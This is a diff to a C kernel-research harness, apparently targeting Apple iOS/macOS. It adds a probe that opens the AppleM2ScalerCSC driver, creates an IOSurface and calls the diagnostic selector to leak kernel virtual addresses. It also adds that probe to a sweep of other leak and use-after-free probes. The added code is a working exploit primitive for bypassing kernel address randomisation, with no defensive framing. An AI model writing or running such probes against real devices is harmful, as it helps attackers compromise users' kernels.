@@ -1135,6 +1135,62 @@ static void iosurface_accel_recon(void)
     sum_line("accel 64760: selmap done");
 }
 
+// ===== AppleM2ScalerCSC get_iosaDiag KVA leak (no CVE, fixed 26.6) =====
+// IOSurfaceAccelerator selector 8 returns activity log; event_payload
+// field (offset 0x18) is not sanitized with vm_kernel_addrperm_external.
+// IOSurface transfer logs the surface KVA as event_payload; reading
+// the diagnostic log leaks the kernel address. Likely CVE-2026-64709.
+static void m2scaler_kva_leak_probe(void)
+{
+    printf("[i] m2scaler: KVA leak via get_iosaDiag start\n");
+    io_service_t svc = iosvc_find("AppleM2ScalerCSCDriver");
+    if (!svc) { printf("[i] m2scaler: driver not found\n"); return; }
+    
+    io_connect_t conn = 0;
+    kern_return_t kr = IOServiceOpen(svc, mach_task_self_, 0, &conn);
+    if (kr != KERN_SUCCESS) {
+        printf("[i] m2scaler: open kr=%#x\n", kr);
+        IOObjectRelease(svc);
+        return;
+    }
+    printf("[i] m2scaler: conn=%#x\n", (unsigned)conn);
+    
+    // Create a test IOSurface
+    int w = 64, h = 64, bpe = 4, pf = 0x42475241; // BGRA
+    CFNumberRef W = CFNumberCreate(NULL, kCFNumberIntType, &w);
+    CFNumberRef H = CFNumberCreate(NULL, kCFNumberIntType, &h);
+    CFNumberRef B = CFNumberCreate(NULL, kCFNumberIntType, &bpe);
+    CFNumberRef P = CFNumberCreate(NULL, kCFNumberIntType, &pf);
+    const void *vk[4] = { CFSTR("IOSurfaceWidth"), CFSTR("IOSurfaceHeight"),
+                          CFSTR("IOSurfaceBytesPerElement"),
+                          CFSTR("IOSurfacePixelFormat") };
+    const void *vv[4] = { W, H, B, P };
+    CFDictionaryRef d = CFDictionaryCreate(NULL, vk, vv, 4,
+        &kCFTypeDictionaryKeyCallBacks, &kCFTypeDictionaryValueCallBacks);
+    IOSurfaceRef s = IOSurfaceCreate(d);
+    CFRelease(d); CFRelease(W); CFRelease(H); CFRelease(B); CFRelease(P);
+    if (!s) { printf("[i] m2scaler: IOSurfaceCreate failed\n"); IOServiceClose(conn); IOObjectRelease(svc); return; }
+    
+    IOSurfaceID sid = IOSurfaceGetID(s);
+    printf("[i] m2scaler: test surface ID=%d\n", sid);
+    
+    // Try to get the diagnostic log (selector 8)
+    // Output buffer: PoC uses 0x8b820 bytes; we'll try smaller
+    uint32_t outsz = 0x2000;
+    void *out = malloc(outsz);
+    memset(out, 0, outsz);
+    uint64_t in = (uint64_t)(uintptr_t)out;
+    kr = IOConnectCallStructMethod(conn, 8, &in, sizeof(in), out, (size_t *)&outsz);
+    printf("[i] m2scaler: get_iosaDiag kr=%#x outsz=%u\n", kr, outsz);
+    
+    free(out);
+    CFRelease(s);
+    IOServiceClose(conn);
+    IOObjectRelease(svc);
+    sum_line("m2scaler: get_iosaDiag kr=%#x", kr);
+    printf("[i] m2scaler: done\n");
+}
+
 // ===== CVE-2026-20687-style UAF probe globals (trimmed for queue cap) =====
 #define JPEG_MAX_RECLAIM 8
 #define JPEG_MAX_STALL 64
@@ -4843,6 +4899,7 @@ static void mediaremoted_probe(void)
         // keystore_probe dropped - sel0/1 are ping selectors, dead end
         // ave_recon dropped - VT clamps dims before kernel, 64747 unreachable via VT
         SWEEP_PHASE(iosurface_accel_recon); // 64760 IOSurfaceAccelerator kernel state leak
+        SWEEP_PHASE(m2scaler_kva_leak_probe); // AppleM2ScalerCSC get_iosaDiag KVA leak (likely CVE-2026-64709)
         SWEEP_PHASE(ane_recon_probe);      // ANE/AVD user-client type census (84494/112696/28928)
         SWEEP_PHASE(aio_kq_leak_probe);  // 84530 AIO kqueue kn_sdata kernel heap ptr leak
         SWEEP_PHASE(cmsg_leak_probe);    // 43654 sbcreatecontrol CMSG padding heap leak
